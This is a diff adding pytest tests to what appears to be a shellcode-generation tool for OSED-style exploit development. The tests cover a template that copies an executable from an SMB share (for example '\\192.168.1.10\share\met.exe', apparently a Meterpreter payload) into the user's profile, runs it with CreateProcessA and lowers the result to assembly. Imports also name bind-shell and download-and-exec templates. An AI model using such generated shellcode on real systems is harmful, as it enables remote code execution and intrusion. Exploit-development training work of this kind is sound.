@@ -30,6 +30,8 @@ from emitrion.workflow.reference import (
     IRUrlDownloadTemplate,
     IRUrlDownloadMoveExecTemplate,
     IRUrlDownloadToUserdirTemplate,
+    IRCopyUserprofileExecTemplate,
+    build_copy_userprofile_exec_workflow,
     WorkflowTemplate,
     build_bind_shell_workflow,
     build_check_path_workflow,
@@ -2292,3 +2294,128 @@ class TestUrlDownloadMoveExecEndToEnd:
         assert "URLDownloadToFileA" in result.contract_md
         assert "MoveFileA" in result.contract_md
         assert "WinExec" in result.contract_md
+
+
+# ---------------------------------------------------------------------------
+# CopyFileExA + CreateProcessA with dynamic user path (OSED exam pattern)
+# ---------------------------------------------------------------------------
+
+
+class TestCopyUserprofileExecWorkflow:
+    def test_workflow_is_valid(self):
+        from emitrion.workflow.validator import validate
+        w = build_copy_userprofile_exec_workflow()
+        result = validate(w)
+        assert result.valid, result.errors
+
+    def test_workflow_has_expected_blocks(self):
+        w = build_copy_userprofile_exec_workflow()
+        names = {b.name for b in w.blocks}
+        assert "entry" in names
+        assert "build_path" in names
+        assert "use_path" in names
+        assert "run_payload" in names
+        assert "success" in names
+        assert "fail" in names
+
+    def test_default_exit_is_terminate_process(self):
+        w = build_copy_userprofile_exec_workflow()
+        success = [b for b in w.blocks if b.name == "success"][0]
+        api_calls = [op for op in success.operations
+                     if hasattr(op, "api_name")]
+        assert any(c.api_name == "TerminateProcess" for c in api_calls)
+
+    def test_custom_src_path(self):
+        from emitrion.workflow.ir import ConstructString
+        w = build_copy_userprofile_exec_workflow(
+            src_path=r"\\10.0.0.1\tools\shell.exe",
+        )
+        strings = [op for b in w.blocks for op in b.operations
+                   if isinstance(op, ConstructString)]
+        src = [s for s in strings if s.name == "src_path"]
+        assert len(src) == 1
+        assert src[0].value == r"\\10.0.0.1\tools\shell.exe"
+
+
+class TestCopyUserprofileExecTemplate:
+    def test_probe_slots_finds_key_apis(self):
+        tmpl = IRCopyUserprofileExecTemplate()
+        config = TemplateConfig()
+        slots = tmpl.probe_slots(config)
+        assert "GetUserNameA" in slots
+        assert "CopyFileExA" in slots
+        assert "CreateProcessA" in slots
+        assert "TerminateProcess" in slots
+        assert "lstrcatA" in slots
+        assert "lstrcpyA" in slots
+        assert "LoadLibraryA" in slots
+
+    def test_probe_slots_finds_structs(self):
+        tmpl = IRCopyUserprofileExecTemplate()
+        config = TemplateConfig()
+        slots = tmpl.probe_slots(config)
+        assert "si" in slots
+        assert "pi" in slots
+
+    def test_cheatsheet_shows_createprocessa(self):
+        tmpl = IRCopyUserprofileExecTemplate()
+        config = TemplateConfig()
+        sheet = tmpl.cheatsheet(config)
+        labels = [label for label, _ in sheet]
+        assert any("CreateProcessA" in l for l in labels)
+
+    def test_default_uses_terminate_process(self):
+        tmpl = IRCopyUserprofileExecTemplate()
+        config = TemplateConfig()
+        slots = tmpl.probe_slots(config)
+        assert "TerminateProcess" in slots
+        assert "ExitProcess" not in slots
+
+
+class TestCopyUserprofileExecLowering:
+    @pytest.fixture
+    def lowered_asm(self, manifest_dir):
+        from emitrion.build import build
+        config = TemplateConfig(
+            src_path=r"\\192.168.1.10\share\met.exe",
+        )
+        result = build(
+            str(manifest_dir / "copy_userprofile_exec.yaml"),
+            template_name="ir_copy_userprofile_exec",
+            config=config,
+            out_dir="/dev/null",
+            assemble=False,
+        )
+        return result.asm
+
+    def test_lowered_asm_contains_key_apis(self, lowered_asm):
+        assert "GetUserNameA" in lowered_asm
+        assert "CopyFileExA" in lowered_asm
+        assert "CreateProcessA" in lowered_asm
+        assert "TerminateProcess" in lowered_asm
+        assert "STARTUPINFOA" in lowered_asm
+
+    def test_lowered_asm_contains_advapi32(self, lowered_asm):
+        assert "advapi32" in lowered_asm
+
+
+class TestCopyUserprofileExecEndToEnd:
+    def test_build_produces_assembly(self, manifest_dir, tmp_path):
+        from emitrion.build import build
+        config = TemplateConfig(
+            src_path=r"\\192.168.1.10\share\met.exe",
+        )
+        result = build(
+            str(manifest_dir / "copy_userprofile_exec.yaml"),
+            template_name="ir_copy_userprofile_exec",
+            config=config,
+            out_dir=str(tmp_path),
+            assemble=False,
+        )
+        assert result.asm
+        assert "main:" in result.asm
+        assert result.contract_md
+        assert "CopyFileExA" in result.contract_md
+        assert "CreateProcessA" in result.contract_md
+        assert "GetUserNameA" in result.contract_md
+        assert "TerminateProcess" in result.contract_md
